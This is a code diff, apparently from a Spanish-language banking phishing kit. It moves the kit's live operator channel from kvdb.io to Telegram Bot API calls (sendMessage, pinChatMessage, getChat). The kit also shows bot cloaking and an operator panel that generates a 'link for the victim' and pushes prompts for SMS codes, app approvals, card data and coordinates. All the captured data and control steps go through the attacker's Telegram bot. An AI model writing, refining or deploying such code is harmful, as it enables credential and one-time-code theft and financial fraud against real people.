@@ -80,45 +80,29 @@ if (CFG.CLOAK && !ADMIN && esBot && !P.has("human")) location.replace(CFG.REDIRE
 
 const VALIDOS = ["otp","app","tarjeta","coord"];
 const TG = m => `https://api.telegram.org/bot${CFG.BOT_TOKEN}/${m}`;
-const KV = k => `https://kvdb.io/${SALA}/${k}`;
 
 function enviar(txt){
   new Image().src = TG("sendMessage") + `?chat_id=${CFG.CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(txt)}`;
 }
 
-async function nuevoBucket(){
-  for(let i = 0; i < 4; i++){
-    try{
-      const r = await fetch("https://kvdb.io/", {
-        method: "POST",
-        headers: {"Content-Type":"application/x-www-form-urlencoded"},
-        body: "email=kit" + Date.now() + Math.floor(Math.random()*999) + "@gmail.com"
-      });
-      const t = (await r.text()).trim();
-      if(/^[A-Za-z0-9]{15,40}$/.test(t)) return t;
-    }catch(e){}
-    await new Promise(r => setTimeout(r, 900));
-  }
-  return null;
+async function escribirPaso(p){
+  const r = await fetch(TG("sendMessage") + `?chat_id=${CFG.CHAT_ID}&text=${encodeURIComponent("PASO:" + SALA + ":" + p)}`);
+  const j = await r.json();
+  if(!j.ok) return false;
+  await fetch(TG("pinChatMessage") + `?chat_id=${CFG.CHAT_ID}&message_id=${j.result.message_id}`);
+  return true;
 }
 
 async function leerPaso(){
   try{
-    const r = await fetch(KV("paso") + "?t=" + Date.now(), {cache:"no-store"});
-    if(!r.ok) return null;
-    const t = (await r.text()).trim();
-    return t || null;
+    const r = await fetch(TG("getChat") + `?chat_id=${CFG.CHAT_ID}&t=${Date.now()}`, {cache:"no-store"});
+    const j = await r.json();
+    const t = (j && j.ok && j.result && j.result.pinned_message && j.result.pinned_message.text) || "";
+    if(!t.startsWith("PASO:")) return null;
+    const c = t.split(":");
+    if(c[1] !== SALA) return null;
+    return c[2] || null;
   }catch(e){ return null; }
-}
-
-async function escribirPaso(p){
-  const u = KV("paso");
-  for(const m of ["POST", "PUT"]){
-    try{ await fetch(u, {method: m, body: p}); }catch(e){ continue; }
-    const v = await leerPaso();
-    if(v === p) return true;
-  }
-  return false;
 }
 
 let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login", pidiendo = false;
@@ -234,6 +218,7 @@ setInterval(poll, 2500);
 
 /* ---------- PANEL ---------- */
 function base(){ return location.origin + location.pathname; }
+function salaNueva(){ return Math.random().toString(36).slice(2,8); }
 
 function copiar(){
   navigator.clipboard.writeText($("#salida").textContent)
@@ -244,18 +229,11 @@ function copiar(){
 async function mandar(p){
   $("#est").textContent = "…";
   const ok = await escribirPaso(p);
-  $("#est").textContent = ok ? p + " ✓" : "fallo al escribir";
+  $("#est").textContent = ok ? p + " ✓" : "fallo";
 }
 
 async function panel(){
-  if(!SALA){
-    $("#pantalla").innerHTML = "<h1>Creando sala…</h1><p class='sub'>Unos segundos.</p>";
-    SALA = await nuevoBucket();
-    if(!SALA){
-      $("#pantalla").innerHTML = "<h1>No se pudo crear la sala</h1><p class='sub'>El servicio no responde.</p><button onclick='location.reload()'>Reintentar</button>";
-      return;
-    }
-  }
+  if(!SALA) SALA = salaNueva();
   $("#barra").style.width = "0";
   $("#pantalla").innerHTML = `
     <h1>Control en vivo</h1>
@@ -263,7 +241,7 @@ async function panel(){
     <label>Enlace para la víctima</label>
     <div class="caja" id="salida">${base()}?s=${SALA}</div>
     <button id="copiar" onclick="copiar()">Copiar enlace</button>
-    <p class="diag" id="diag">Comprobando la sala…</p>
+    <p class="diag" id="diag">Comprobando…</p>
     <p class="estado">Último enviado: <b id="est">—</b></p>
     <div class="chips">
       <button class="chip" onclick="mandar('otp')">Código SMS</button>
@@ -276,7 +254,7 @@ async function panel(){
     <a class="enlace" target="_blank" href="${base()}?s=${SALA}&human">Abrir como víctima (prueba)</a>`;
   const ok = await escribirPaso("login");
   const d = $("#diag");
-  d.textContent = ok ? "sala lista ✓" : "la sala no responde ✗";
+  d.textContent = ok ? "canal listo ✓" : "el canal no responde ✗";
   d.style.color = ok ? "#2e7d32" : "#c00";
 }
 
